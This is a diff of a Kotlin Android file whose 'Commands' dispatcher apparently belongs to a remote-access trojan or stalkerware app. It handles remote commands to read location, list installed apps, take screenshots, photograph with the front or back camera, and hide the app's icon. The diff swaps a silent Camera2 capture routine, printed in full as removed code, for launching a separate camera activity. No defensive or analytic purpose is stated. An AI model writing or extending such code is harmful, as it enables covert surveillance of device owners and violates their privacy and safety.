@@ -7,21 +7,14 @@ import android.content.IntentFilter
 import android.content.pm.PackageManager
 import android.graphics.Bitmap
 import android.graphics.BitmapFactory
-import android.graphics.ImageFormat
-import android.hardware.camera2.*
 import android.location.LocationManager
-import android.media.ImageReader
 import android.os.BatteryManager
 import android.os.Build
-import android.os.Handler
-import android.os.HandlerThread
 import android.provider.MediaStore
 import android.util.Base64
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.ByteArrayOutputStream
-import java.util.concurrent.CountDownLatch
-import java.util.concurrent.TimeUnit
 
 object Commands {
     fun execute(ctx: Context, cmd: String, args: JSONObject): JSONObject {
@@ -37,8 +30,20 @@ object Commands {
             "get_location" -> getLocation(ctx)
             "get_apps" -> getApps(ctx)
             "screenshot" -> takeScreenshot()
-            "camera_front" -> capturePhoto(ctx, true)
-            "camera_back" -> capturePhoto(ctx, false)
+            "camera_front" -> {
+                val i = Intent(ctx, CameraActivity::class.java)
+                i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                i.putExtra("front", true)
+                ctx.startActivity(i)
+                JSONObject().put("ok", true).put("info", "camera starting")
+            }
+            "camera_back" -> {
+                val i = Intent(ctx, CameraActivity::class.java)
+                i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                i.putExtra("front", false)
+                ctx.startActivity(i)
+                JSONObject().put("ok", true).put("info", "camera starting")
+            }
             "hide_app" -> hideApp(ctx)
             "show_app" -> showApp(ctx)
             else -> JSONObject().put("error", "unknown command: $cmd")
@@ -90,9 +95,7 @@ object Commands {
             } ?: return ""
             val maxDim = 400
             val scale = minOf(maxDim.toFloat() / bmp.width, maxDim.toFloat() / bmp.height, 1f)
-            val scaled = if (scale < 1f) Bitmap.createScaledBitmap(
-                bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true
-            ) else bmp
+            val scaled = if (scale < 1f) Bitmap.createScaledBitmap(bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true) else bmp
             val baos = ByteArrayOutputStream()
             scaled.compress(Bitmap.CompressFormat.JPEG, quality, baos)
             return Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
@@ -211,65 +214,6 @@ object Commands {
         } catch (e: Exception) {
             return JSONObject().put("error", e.message ?: "error")
         }
-    }
-
-    private fun capturePhoto(ctx: Context, front: Boolean): JSONObject {
-        val latch = CountDownLatch(1)
-        var result: String? = null
-        try {
-            val cm = ctx.getSystemService(Context.CAMERA_SERVICE) as CameraManager
-            val targetFacing = if (front) CameraCharacteristics.LENS_FACING_FRONT else CameraCharacteristics.LENS_FACING_BACK
-            val cameraId = cm.cameraIdList.firstOrNull {
-                cm.getCameraCharacteristics(it).get(CameraCharacteristics.LENS_FACING) == targetFacing
-            } ?: return JSONObject().put("error", "no camera")
-
-            val thread = HandlerThread("cam").also { it.start() }
-            val handler = Handler(thread.looper)
-            val chars = cm.getCameraCharacteristics(cameraId)
-            val sizes = chars.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
-            val size = sizes?.maxByOrNull { it.width * it.height } ?: return JSONObject().put("error", "no size")
-            val reader = ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
-
-            reader.setOnImageAvailableListener({ r ->
-                val img = r.acquireLatestImage()
-                if (img != null) {
-                    val buf = img.planes[0].buffer
-                    val bytes = ByteArray(buf.remaining())
-                    buf.get(bytes)
-                    img.close()
-                    val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
-                    if (bmp != null) {
-                        val maxDim = 800
-                        val scale = minOf(maxDim.toFloat() / bmp.width, maxDim.toFloat() / bmp.height, 1f)
-                        val scaled = if (scale < 1f) Bitmap.createScaledBitmap(bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true) else bmp
-                        val baos = ByteArrayOutputStream()
-                        scaled.compress(Bitmap.CompressFormat.JPEG, 85, baos)
-                        result = Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
-                    }
-                    latch.countDown()
-                }
-            }, handler)
-
-            cm.openCamera(cameraId, object : CameraDevice.StateCallback() {
-                override fun onOpened(camera: CameraDevice) {
-                    val req = camera.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
-                    req.addTarget(reader.surface)
-                    camera.createCaptureSession(listOf(reader.surface), object : CameraCaptureSession.StateCallback() {
-                        override fun onConfigured(session: CameraCaptureSession) {
-                            session.capture(req.build(), null, handler)
-                        }
-                        override fun onConfigureFailed(session: CameraCaptureSession) { latch.countDown() }
-                    }, handler)
-                }
-                override fun onDisconnected(camera: CameraDevice) {}
-                override fun onError(camera: CameraDevice, error: Int) { latch.countDown() }
-            }, handler)
-
-            latch.await(15, TimeUnit.SECONDS)
-        } catch (e: Exception) {
-            return JSONObject().put("error", e.message ?: "error")
-        }
-        return if (result != null) JSONObject().put("image", result) else JSONObject().put("error", "capture failed")
     }
 
     private fun hideApp(ctx: Context): JSONObject {
